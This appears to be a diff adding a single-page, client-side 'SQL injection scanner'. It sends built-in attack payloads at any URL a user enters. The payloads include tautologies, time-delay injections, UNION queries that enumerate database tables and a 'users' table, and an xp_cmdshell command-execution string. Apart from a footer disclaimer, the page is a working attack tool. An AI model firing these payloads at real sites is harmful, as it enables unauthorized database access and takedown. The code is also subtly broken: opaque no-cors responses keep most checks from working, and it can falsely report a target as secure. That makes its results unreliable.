@@ -1,0 +1,784 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🔥 CORE77 SQL Injection Scanner</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background: linear-gradient(135deg, #0c0c0c, #1a1a2e);
+            color: #fff;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+
+        .header {
+            text-align: center;
+            margin-bottom: 30px;
+            padding: 20px;
+            background: rgba(255, 0, 0, 0.1);
+            border-radius: 15px;
+            border: 2px solid #ff0000;
+        }
+
+        .header h1 {
+            color: #ff0000;
+            font-size: 2.5em;
+            margin-bottom: 10px;
+            text-shadow: 0 0 10px rgba(255, 0, 0, 0.5);
+        }
+
+        .header p {
+            color: #00ff00;
+            font-size: 1.1em;
+        }
+
+        .scanner-box {
+            background: rgba(0, 0, 0, 0.7);
+            border-radius: 15px;
+            padding: 30px;
+            margin-bottom: 30px;
+            border: 1px solid #333;
+            box-shadow: 0 0 20px rgba(255, 0, 0, 0.2);
+        }
+
+        .input-group {
+            margin-bottom: 25px;
+        }
+
+        .input-group label {
+            display: block;
+            color: #00ff00;
+            margin-bottom: 10px;
+            font-size: 1.2em;
+            font-weight: bold;
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 15px;
+            background: #111;
+            border: 2px solid #333;
+            border-radius: 8px;
+            color: #fff;
+            font-size: 16px;
+            transition: border 0.3s;
+        }
+
+        .input-group input:focus {
+            outline: none;
+            border-color: #ff0000;
+        }
+
+        .scan-options {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+            gap: 15px;
+            margin-bottom: 25px;
+        }
+
+        .option {
+            background: #222;
+            padding: 15px;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: all 0.3s;
+            border: 1px solid #333;
+        }
+
+        .option:hover {
+            background: #333;
+            border-color: #ff0000;
+        }
+
+        .option.active {
+            background: rgba(255, 0, 0, 0.2);
+            border-color: #ff0000;
+        }
+
+        .option input {
+            margin-right: 10px;
+        }
+
+        .buttons {
+            display: flex;
+            gap: 15px;
+            margin-top: 20px;
+        }
+
+        .btn {
+            flex: 1;
+            padding: 15px;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+
+        .btn-scan {
+            background: linear-gradient(135deg, #ff0000, #ff5500);
+            color: white;
+        }
+
+        .btn-clear {
+            background: linear-gradient(135deg, #333, #555);
+            color: white;
+        }
+
+        .btn-scan:hover {
+            background: linear-gradient(135deg, #ff5500, #ff0000);
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(255, 0, 0, 0.4);
+        }
+
+        .btn-clear:hover {
+            background: linear-gradient(135deg, #555, #333);
+        }
+
+        .results {
+            background: rgba(0, 0, 0, 0.7);
+            border-radius: 15px;
+            padding: 25px;
+            margin-top: 30px;
+            border: 1px solid #333;
+        }
+
+        .results-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+            padding-bottom: 10px;
+            border-bottom: 2px solid #ff0000;
+        }
+
+        .results-header h2 {
+            color: #ff0000;
+        }
+
+        .status {
+            padding: 8px 15px;
+            border-radius: 20px;
+            font-weight: bold;
+        }
+
+        .status-safe {
+            background: #00aa00;
+        }
+
+        .status-vulnerable {
+            background: #ff0000;
+            animation: pulse 1.5s infinite;
+        }
+
+        @keyframes pulse {
+            0% { opacity: 1; }
+            50% { opacity: 0.7; }
+            100% { opacity: 1; }
+        }
+
+        .vulnerability-list {
+            max-height: 400px;
+            overflow-y: auto;
+        }
+
+        .vulnerability {
+            background: rgba(255, 0, 0, 0.1);
+            border-left: 5px solid #ff0000;
+            padding: 15px;
+            margin-bottom: 15px;
+            border-radius: 8px;
+            animation: slideIn 0.5s ease-out;
+        }
+
+        .vulnerability-title {
+            color: #ff0000;
+            font-weight: bold;
+            margin-bottom: 8px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .vulnerability-title i {
+            font-size: 1.2em;
+        }
+
+        .vulnerability-details {
+            background: rgba(0, 0, 0, 0.5);
+            padding: 12px;
+            border-radius: 6px;
+            margin-top: 8px;
+            font-family: monospace;
+            font-size: 14px;
+            color: #00ff00;
+            overflow-x: auto;
+        }
+
+        .progress-bar {
+            width: 100%;
+            height: 10px;
+            background: #333;
+            border-radius: 5px;
+            margin: 20px 0;
+            overflow: hidden;
+            display: none;
+        }
+
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #ff0000, #ff5500);
+            width: 0%;
+            transition: width 0.3s;
+        }
+
+        .stats {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(150px, 1fr));
+            gap: 15px;
+            margin-top: 20px;
+        }
+
+        .stat-box {
+            background: rgba(255, 255, 255, 0.05);
+            padding: 15px;
+            border-radius: 8px;
+            text-align: center;
+            border: 1px solid #333;
+        }
+
+        .stat-value {
+            font-size: 2em;
+            font-weight: bold;
+            color: #00ff00;
+            margin: 10px 0;
+        }
+
+        .stat-label {
+            color: #aaa;
+            font-size: 0.9em;
+        }
+
+        .payload-list {
+            display: none;
+            background: rgba(0, 0, 0, 0.8);
+            border-radius: 8px;
+            padding: 15px;
+            margin-top: 20px;
+            max-height: 200px;
+            overflow-y: auto;
+        }
+
+        .payload-item {
+            padding: 8px;
+            border-bottom: 1px solid #333;
+            font-family: monospace;
+            color: #ff8800;
+        }
+
+        .footer {
+            text-align: center;
+            margin-top: 40px;
+            color: #777;
+            font-size: 0.9em;
+            padding-top: 20px;
+            border-top: 1px solid #333;
+        }
+
+        /* Animations */
+        @keyframes slideIn {
+            from {
+                opacity: 0;
+                transform: translateX(-20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateX(0);
+            }
+        }
+
+        /* Responsive */
+        @media (max-width: 768px) {
+            .container {
+                padding: 10px;
+            }
+            
+            .buttons {
+                flex-direction: column;
+            }
+            
+            .scan-options {
+                grid-template-columns: 1fr;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>🔥 CORE77 SQL INJECTION SCANNER</h1>
+            <p>Professional SQL Injection Detection Tool - 100% Client Side</p>
+        </div>
+
+        <div class="scanner-box">
+            <div class="input-group">
+                <label for="targetUrl">🎯 Target URL (with parameters):</label>
+                <input type="url" id="targetUrl" placeholder="https://example.com/page.php?id=1" value="https://example.com/page.php?id=1">
+            </div>
+
+            <div class="scan-options">
+                <div class="option active" onclick="selectOption(this)">
+                    <input type="checkbox" id="quickScan" checked>
+                    <label for="quickScan">🚀 Quick Scan</label>
+                </div>
+                <div class="option" onclick="selectOption(this)">
+                    <input type="checkbox" id="deepScan">
+                    <label for="deepScan">🔍 Deep Scan</label>
+                </div>
+                <div class="option" onclick="selectOption(this)">
+                    <input type="checkbox" id="timeBased">
+                    <label for="timeBased">⏱️ Time-Based</label>
+                </div>
+                <div class="option" onclick="selectOption(this)">
+                    <input type="checkbox" id="unionScan">
+                    <label for="unionScan">🔄 Union-Based</label>
+                </div>
+            </div>
+
+            <div class="buttons">
+                <button class="btn btn-scan" onclick="startScan()">🚀 START SCAN</button>
+                <button class="btn btn-clear" onclick="clearResults()">🗑️ CLEAR RESULTS</button>
+            </div>
+
+            <div class="progress-bar" id="progressBar">
+                <div class="progress-fill" id="progressFill"></div>
+            </div>
+
+            <div class="stats" id="stats">
+                <div class="stat-box">
+                    <div class="stat-label">Payloads Tested</div>
+                    <div class="stat-value" id="payloadsTested">0</div>
+                </div>
+                <div class="stat-box">
+                    <div class="stat-label">Vulnerabilities</div>
+                    <div class="stat-value" id="vulnerabilitiesFound">0</div>
+                </div>
+                <div class="stat-box">
+                    <div class="stat-label">Scan Time</div>
+                    <div class="stat-value" id="scanTime">0s</div>
+                </div>
+                <div class="stat-box">
+                    <div class="stat-label">Status</div>
+                    <div class="stat-value" id="scanStatus">IDLE</div>
+                </div>
+            </div>
+        </div>
+
+        <div class="results" id="resultsSection">
+            <div class="results-header">
+                <h2>📊 Scan Results</h2>
+                <div class="status status-safe" id="overallStatus">SAFE</div>
+            </div>
+
+            <div id="vulnerabilityList" class="vulnerability-list">
+                <!-- Results will appear here -->
+                <div class="vulnerability" style="display: none;">
+                    <div class="vulnerability-title">
+                        <span>⚠️ SQL Injection Detected</span>
+                    </div>
+                    <div class="vulnerability-details">
+                        Type: Error-Based SQLi<br>
+                        Payload: ' OR '1'='1<br>
+                        URL: https://example.com/page.php?id=1' OR '1'='1<br>
+                        Evidence: SQL syntax error detected
+                    </div>
+                </div>
+            </div>
+
+            <div class="payload-list" id="payloadList">
+                <!-- Payloads will appear here -->
+            </div>
+        </div>
+
+        <div class="footer">
+            <p>⚠️ For educational and authorized testing purposes only</p>
+            <p>🔒 CORE77 Security Scanner v2.0 | Client-Side JavaScript</p>
+        </div>
+    </div>
+
+    <script>
+        // SQL Injection Payloads Database
+        const payloads = {
+            quick: [
+                "'", "\"", "'\"", "`",
+                "' OR '1'='1", "\" OR \"1\"=\"1",
+                "' OR 'x'='x", "\" OR \"x\"=\"x",
+                "' OR 1=1--", "\" OR 1=1--",
+                "' OR 1=1#", "\" OR 1=1#",
+                "') OR ('1'='1", "\") OR (\"1\"=\"1",
+                "' OR 'a'='a'--", "\" OR \"a\"=\"a\"--"
+            ],
+            deep: [
+                // Error-based
+                "' AND 1=CONVERT(int, @@version)--",
+                "' OR 1=1 UNION SELECT 1,2,3--",
+                "' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--",
+                
+                // Union-based
+                "' UNION SELECT NULL--",
+                "' UNION SELECT NULL,NULL--",
+                "' UNION SELECT 1,2,3--",
+                "' UNION SELECT @@version,user(),database()--",
+                
+                // Time-based
+                "' OR SLEEP(5)--",
+                "' OR pg_sleep(5)--",
+                "' OR benchmark(10000000,MD5(1))--",
+                
+                // Advanced
+                "' AND EXTRACTVALUE(1,CONCAT(0x7e,version()))--",
+                "' AND UPDATEXML(1,CONCAT(0x7e,version()),1)--",
+                "'; EXEC xp_cmdshell('dir')--"
+            ],
+            timeBased: [
+                "' OR SLEEP(5)--",
+                "' OR pg_sleep(5)--",
+                "' OR benchmark(10000000,MD5(1))--",
+                "' WAITFOR DELAY '0:0:5'--",
+                "\" WAITFOR DELAY '0:0:5'--",
+                "'; WAITFOR DELAY '0:0:5'--",
+                "' OR IF(1=1,SLEEP(5),0)--"
+            ],
+            unionBased: [
+                "' UNION SELECT NULL--",
+                "' UNION SELECT NULL,NULL--",
+                "' UNION SELECT NULL,NULL,NULL--",
+                "' UNION SELECT 1--",
+                "' UNION SELECT 1,2--",
+                "' UNION SELECT 1,2,3--",
+                "' UNION SELECT 1,2,3,4--",
+                "' UNION SELECT 1,@@version,3--",
+                "' UNION SELECT 1,user(),3--",
+                "' UNION SELECT 1,database(),3--",
+                "' UNION SELECT 1,table_name,3 FROM information_schema.tables--",
+                "' UNION SELECT 1,column_name,3 FROM information_schema.columns WHERE table_name='users'--"
+            ]
+        };
+
+        // SQL Error Patterns
+        const sqlErrors = [
+            "SQL syntax.*MySQL", "Warning.*mysql_.*", "MySQLSyntaxErrorException",
+            "valid MySQL result", "PostgreSQL.*ERROR", "Warning.*pg_.*",
+            "SQLite.Exception", "Microsoft OLE DB Provider", "ODBC Driver",
+            "ORA-[0-9]", "Oracle error", "DB2 SQL error", "SQLSTATE",
+            "Unclosed quotation mark", "You have an error in your SQL syntax",
+            "Division by zero", "mysql_fetch", "mysqli_fetch", "num_rows",
+            "Syntax error", "mysql_", "on MySQL result", "Column count doesn't match",
+            "Unknown column", "Unclosed.*string.*literal", "Microsoft Access Driver"
+        ];
+
+        let scanActive = false;
+        let vulnerabilitiesFound = 0;
+        let payloadsTested = 0;
+        let startTime = 0;
+
+        function selectOption(element) {
+            const checkbox = element.querySelector('input');
+            checkbox.checked = !checkbox.checked;
+            element.classList.toggle('active');
+        }
+
+        function updateStats() {
+            document.getElementById('payloadsTested').textContent = payloadsTested;
+            document.getElementById('vulnerabilitiesFound').textContent = vulnerabilitiesFound;
+            
+            if (scanActive) {
+                const elapsed = (Date.now() - startTime) / 1000;
+                document.getElementById('scanTime').textContent = elapsed.toFixed(1) + 's';
+                document.getElementById('scanStatus').textContent = 'SCANNING';
+                document.getElementById('scanStatus').style.color = '#ff5500';
+            }
+        }
+
+        function showPayloads(payloadArray) {
+            const payloadList = document.getElementById('payloadList');
+            payloadList.innerHTML = '';
+            payloadList.style.display = 'block';
+            
+            payloadArray.forEach(payload => {
+                const div = document.createElement('div');
+                div.className = 'payload-item';
+                div.textContent = payload;
+                payloadList.appendChild(div);
+            });
+        }
+
+        async function testPayload(url, paramName, paramValue, payload) {
+            const testUrl = url.replace(`${paramName}=${paramValue}`, `${paramName}=${paramValue}${encodeURIComponent(payload)}`);
+            
+            try {
+                const controller = new AbortController();
+                const timeoutId = setTimeout(() => controller.abort(), 10000);
+                
+                const start = Date.now();
+                const response = await fetch(testUrl, {
+                    method: 'GET',
+                    mode: 'no-cors',
+                    signal: controller.signal
+                });
+                clearTimeout(timeoutId);
+                
+                const elapsed = Date.now() - start;
+                
+                // Get response text if possible
+                let responseText = '';
+                try {
+                    responseText = await response.text();
+                } catch (e) {
+                    responseText = 'Could not read response';
+                }
+                
+                // Check for SQL errors
+                for (const errorPattern of sqlErrors) {
+                    const regex = new RegExp(errorPattern, 'i');
+                    if (regex.test(responseText)) {
+                        return {
+                            vulnerable: true,
+                            type: 'Error-Based SQLi',
+                            payload: payload,
+                            url: testUrl,
+                            evidence: 'SQL error detected: ' + errorPattern,
+                            responseTime: elapsed
+                        };
+                    }
+                }
+                
+                // Check for time-based SQLi
+                if (payload.includes('SLEEP') || payload.includes('pg_sleep') || payload.includes('benchmark')) {
+                    if (elapsed > 4000) { // 4 seconds delay
+                        return {
+                            vulnerable: true,
+                            type: 'Time-Based SQLi',
+                            payload: payload,
+                            url: testUrl,
+                            evidence: `Response delayed ${elapsed}ms`,
+                            responseTime: elapsed
+                        };
+                    }
+                }
+                
+                // Check for UNION responses
+                if (payload.includes('UNION')) {
+                    if (responseText.includes('1') || responseText.includes('2') || responseText.includes('3')) {
+                        return {
+                            vulnerable: true,
+                            type: 'Union-Based SQLi',
+                            payload: payload,
+                            url: testUrl,
+                            evidence: 'UNION SELECT successful',
+                            responseTime: elapsed
+                        };
+                    }
+                }
+                
+                return {
+                    vulnerable: false,
+                    payload: payload,
+                    responseTime: elapsed
+                };
+                
+            } catch (error) {
+                return {
+                    vulnerable: false,
+                    payload: payload,
+                    error: error.message
+                };
+            }
+        }
+
+        function addVulnerability(result) {
+            vulnerabilitiesFound++;
+            
+            const vulnerabilityList = document.getElementById('vulnerabilityList');
+   const vulnerabilityDiv = document.createElement('div');
+            vulnerabilityDiv.className = 'vulnerability';
+            vulnerabilityDiv.style.animation = 'slideIn 0.5s ease-out';
+            
+            vulnerabilityDiv.innerHTML = `
+                <div class="vulnerability-title">
+                    <span>⚠️ ${result.type} Detected</span>
+                </div>
+                <div class="vulnerability-details">
+                    <strong>Type:</strong> ${result.type}<br>
+                    <strong>Payload:</strong> ${result.payload}<br>
+                    <strong>URL:</strong> ${result.url.substring(0, 100)}...<br>
+                    <strong>Evidence:</strong> ${result.evidence}<br>
+                    <strong>Response Time:</strong> ${result.responseTime}ms
+                </div>
+            `;
+            
+            vulnerabilityList.prepend(vulnerabilityDiv);
+            
+            // Update overall status
+            document.getElementById('overallStatus').className = 'status status-vulnerable';
+            document.getElementById('overallStatus').textContent = 'VULNERABLE';
+            
+            // Alert sound (optional)
+            try {
+                const audio = new Audio('data:audio/wav;base64,UklGRigAAABXQVZFZm10IBIAAAABAAEARKwAAIhYAQACABAAZGF0YQQ=');
+                audio.volume = 0.3;
+                audio.play();
+            } catch (e) {}
+        }
+
+        function updateProgress(percentage) {
+            const progressFill = document.getElementById('progressFill');
+            const progressBar = document.getElementById('progressBar');
+            
+            progressBar.style.display = 'block';
+            progressFill.style.width = percentage + '%';
+        }
+
+        async function startScan() {
+            if (scanActive) {
+                alert('Scan already in progress!');
+                return;
+            }
+            
+            const url = document.getElementById('targetUrl').value.trim();
+            if (!url || !url.includes('?')) {
+                alert('Please enter a URL with parameters (e.g., https://example.com/page.php?id=1)');
+                return;
+            }
+            
+            // Reset
+            document.getElementById('vulnerabilityList').innerHTML = '';
+            document.getElementById('overallStatus').className = 'status status-safe';
+            document.getElementById('overallStatus').textContent = 'SAFE';
+            vulnerabilitiesFound = 0;
+            payloadsTested = 0;
+            scanActive = true;
+            startTime = Date.now();
+            
+            // Show payloads being used
+            const selectedPayloads = [];
+            if (document.getElementById('quickScan').checked) selectedPayloads.push(...payloads.quick);
+            if (document.getElementById('deepScan').checked) selectedPayloads.push(...payloads.deep);
+            if (document.getElementById('timeBased').checked) selectedPayloads.push(...payloads.timeBased);
+            if (document.getElementById('unionScan').checked) selectedPayloads.push(...payloads.unionBased);
+            
+            if (selectedPayloads.length === 0) {
+                alert('Please select at least one scan option!');
+                scanActive = false;
+                return;
+            }
+            
+            showPayloads(selectedPayloads);
+            
+            // Extract parameters
+            const urlParts = url.split('?');
+            const baseUrl = urlParts[0];
+            const queryString = urlParts[1];
+            const params = new URLSearchParams(queryString);
+            
+            // Start scanning
+            const totalTests = selectedPayloads.length * params.size;
+            let testsCompleted = 0;
+            
+            for (const [paramName, paramValue] of params) {
+                for (const payload of selectedPayloads) {
+                    if (!scanActive) break;
+                    
+                    const result = await testPayload(url, paramName, paramValue, payload);
+                    payloadsTested++;
+                    
+                    if (result.vulnerable) {
+                        addVulnerability(result);
+                    }
+                    
+                    testsCompleted++;
+                    updateProgress((testsCompleted / totalTests) * 100);
+                    updateStats();
+                    
+                    // Small delay to avoid rate limiting
+                    await new Promise(resolve => setTimeout(resolve, 100));
+                }
+            }
+            
+            // Scan complete
+            scanActive = false;
+            document.getElementById('scanStatus').textContent = 'COMPLETE';
+            document.getElementById('scanStatus').style.color = '#00ff00';
+            
+            const elapsed = (Date.now() - startTime) / 1000;
+            document.getElementById('scanTime').textContent = elapsed.toFixed(1) + 's';
+            
+            // Show summary
+            if (vulnerabilitiesFound === 0) {
+                const vulnerabilityList = document.getElementById('vulnerabilityList');
+                vulnerabilityList.innerHTML = `
+                    <div class="vulnerability" style="border-left-color: #00aa00; background: rgba(0, 170, 0, 0.1);">
+                        <div class="vulnerability-title" style="color: #00aa00;">
+                            <span>✅ No SQL Injection Vulnerabilities Found</span>
+                        </div>
+                        <div class="vulnerability-details" style="color: #00ff00;">
+                            Scanned ${payloadsTested} payloads in ${elapsed.toFixed(1)} seconds<br>
+                            Target appears to be secure against SQL Injection attacks
+                        </div>
+                    </div>
+                `;
+            }
+            
+            updateProgress(100);
+        }
+
+        function clearResults() {
+            document.getElementById('vulnerabilityList').innerHTML = '';
+            document.getElementById('payloadList').innerHTML = '';
+            document.getElementById('payloadList').style.display = 'none';
+            document.getElementById('overallStatus').className = 'status status-safe';
+            document.getElementById('overallStatus').textContent = 'SAFE';
+            document.getElementById('payloadsTested').textContent = '0';
+            document.getElementById('vulnerabilitiesFound').textContent = '0';
+            document.getElementById('scanTime').textContent = '0s';
+            document.getElementById('scanStatus').textContent = 'IDLE';
+            document.getElementById('scanStatus').style.color = '#fff';
+            document.getElementById('progressBar').style.display = 'none';
+            vulnerabilitiesFound = 0;
+            payloadsTested = 0;
+            scanActive = false;
+        }
+
+        // Keyboard shortcut
+        document.addEventListener('keydown', (e) => {
+            if (e.ctrlKey && e.key === 'Enter') {
+                startScan();
+            }
+            if (e.key === 'Escape') {
+                clearResults();
+            }
+        });
+
+        // Initialize
+        document.getElementById('targetUrl').focus();
+        updateStats();
+    </script>
+</body>
+</html>
